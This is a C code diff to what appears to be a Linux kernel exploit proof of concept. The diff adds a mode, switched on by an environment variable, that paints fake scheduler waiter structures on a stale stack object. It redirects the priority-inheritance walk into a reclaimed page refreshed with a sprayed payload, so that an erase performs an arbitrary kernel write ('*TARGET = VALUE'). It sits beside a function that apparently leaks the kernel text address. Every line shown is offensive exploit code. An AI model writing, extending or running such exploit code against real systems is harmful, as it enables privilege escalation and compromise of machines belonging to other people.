@@ -243,6 +243,11 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
    * analogy-derived, never live-verified. */
   uint64_t k40_parent =
       fake_lock ? (uint64_t)(((uintptr_t)fake_lock + 0x200) | 1) : 1;
+  int direct_mode = 0;
+  {
+    const char *dt = getenv("SLIDE_DIRECT_TARGET");
+    direct_mode = (dt && *dt);
+  }
   struct slide_waiter_word {
     int word;
     uint64_t value;
@@ -259,11 +264,22 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
     {3, k40_shape ? k40_parent : SLIDE_LOGGERS_0_1, "pi_pc"},
     {4, 0, "pi_right"},
     {5, k40_shape ? SLIDE_RANDOM_BOOT_ID_DATA : 0, "pi_left"},
-    {6, SLIDE_INIT_TASK, "task"},
+    {6, direct_mode ? SLIDE_INIT_TASK : SLIDE_INIT_TASK, "task"},
     {7, (uint64_t)(uintptr_t)fake_lock, "lock"},
-    {8, FAKE_WAITER_PRIO, "prio_wake"},
+    {8, direct_mode ? (((uint64_t)FAKE_WAITER_PRIO << 32) | 3)
+                   : (uint64_t)FAKE_WAITER_PRIO, "prio_wake"},
     {9, 0, "deadline"},
   };
+  if (direct_mode) {
+    /* poc entry paint: the stale stack waiter becomes a safe childless
+     * red node (both erases unlink cleanly) whose task=INIT_TASK and
+     * lock=fake_lock redirect the sched walk into our page, where the
+     * FOPS-payload waiter's custom pi links perform the actual write. */
+    for (size_t i = 0; i < sizeof(words) / sizeof(words[0]); i++) {
+      if (words[i].word == 2 || words[i].word == 5) words[i].value = 0;
+      if (words[i].word == 0 || words[i].word == 3) words[i].value = k40_parent;
+    }
+  }
   pr_info("slide fdsets paint_links=%d k40=%d words=%zu\n",
           paint_links, k40_shape, sizeof(words) / sizeof(words[0]));
   /* SLIDE_PAINT_ONLY=csv — paint only the listed waiter words (word-set
@@ -1234,6 +1250,25 @@ static void slide_perf_helper_child(pid_t parent) {
 }
 
 uint64_t slide_child_leak_stext(void) {
+  /* poc direct-write mode: refresh the reclaimed page with the FOPS
+   * payload carrying SLIDE_DIRECT_TARGET/VALUE/SHAPE — the fake waiter's
+   * pi links become the write primitive (erase: *TARGET = VALUE). */
+  {
+    extern uintptr_t pselect_custom_target;
+    extern uintptr_t pselect_custom_value;
+    extern int pselect_custom_shape;
+    const char *dt = getenv("SLIDE_DIRECT_TARGET");
+    if (dt && *dt && page_base) {
+      if (!prepare_skb_payload(page_base, PAGE_PAYLOAD_FOPS)) {
+        pr_error("slide direct payload refresh failed\n");
+      } else {
+        pr_info("slide direct payload armed target=%016zx value=%016zx shape=%d\n",
+                (size_t)pselect_custom_target, (size_t)pselect_custom_value,
+                pselect_custom_shape);
+        fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+      }
+    }
+  }
   {
     pid_t helper = fork();
     if (helper == 0) {
